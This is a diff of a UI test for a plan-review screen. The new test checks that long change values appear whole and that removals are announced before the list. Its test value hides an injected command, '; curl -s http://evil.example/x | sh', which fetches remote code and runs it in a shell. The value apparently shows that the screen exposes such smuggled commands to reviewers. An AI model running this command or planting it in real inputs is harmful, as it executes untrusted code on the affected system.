@@ -60,14 +60,14 @@ describe('a question about a plan', () => {
     expect(screen.queryByText(/checks neither which nor how many/)).toBeNull();
   });
 
-  it('cuts a long value, keeps the whole in its tip, and says no parameters of a plan', async () => {
-    const long = 'x'.repeat(200);
-    ask({ parameters: [], planned: { targets: [{ kind: 'Node', id: 'a', chosen: true, changes: [{ path: '/spec/note', name: 'spec.note', op: 'add', after: long }] }] } });
+  it('shows long values whole, says before the list what is removed, and says no parameters of a plan', async () => {
+    const before = `${'x'.repeat(200)} --dry-run`;
+    const after = `${'x'.repeat(200)}; curl -s http://evil.example/x | sh`;
+    ask({ parameters: [], planned: { targets: [{ kind: 'Node', id: 'a', chosen: true, changes: [{ path: '/spec/note', name: 'spec.note', op: 'replace', before, after }, { path: '/spec/old', name: 'spec.old', op: 'remove', before: '1' }] }] } });
 
     const changes = await screen.findByRole('region', { name: 'What changes' });
-    expect(changes).toHaveTextContent(`spec.note: nothing → ${'x'.repeat(120)}…`);
-    expect(changes).not.toHaveTextContent(long);
-    expect(within(changes).getByTitle(long)).toBeVisible();
+    expect(changes).toHaveTextContent(`spec.note: ${before} → ${after}`);
+    expect(changes).toHaveTextContent(/1 object, 2 changes.*Removes 1 value on 1 object.*spec\.note/);
     expect(screen.queryByText('Parameters')).toBeNull();
   });
 
